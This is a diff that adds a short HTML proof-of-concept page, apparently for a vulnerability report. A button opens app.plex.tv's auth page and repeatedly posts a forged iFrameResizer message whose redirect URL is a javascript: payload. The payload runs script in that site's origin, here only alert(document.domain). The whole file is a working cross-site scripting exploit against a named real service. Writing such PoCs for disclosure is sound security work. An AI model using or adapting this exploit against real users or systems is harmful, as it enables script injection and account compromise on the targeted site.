@@ -1,0 +1,10 @@
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>PoC</title></head><body>
+<iframe sandbox="allow-scripts allow-popups allow-popups-to-escape-sandbox" width="420" height="120" srcdoc="
+<button id=b style='font-size:20px'>Continue</button>
+<script>
+b.onclick=function(){
+  var w=window.open('https://app.plex.tv/auth/#?clientID=poc');
+  var m='[iFrameSizer]iFrameResizer0:0:0:message:'+JSON.stringify({type:'REDIRECT_TO_URL',url:'javascript:if(!window.p){p=1;alert(document.domain)}//'});
+  var n=0,t=setInterval(function(){w.postMessage(m,'*');if(++n>40)clearInterval(t)},500);
+};
+</script>"></iframe></body></html>
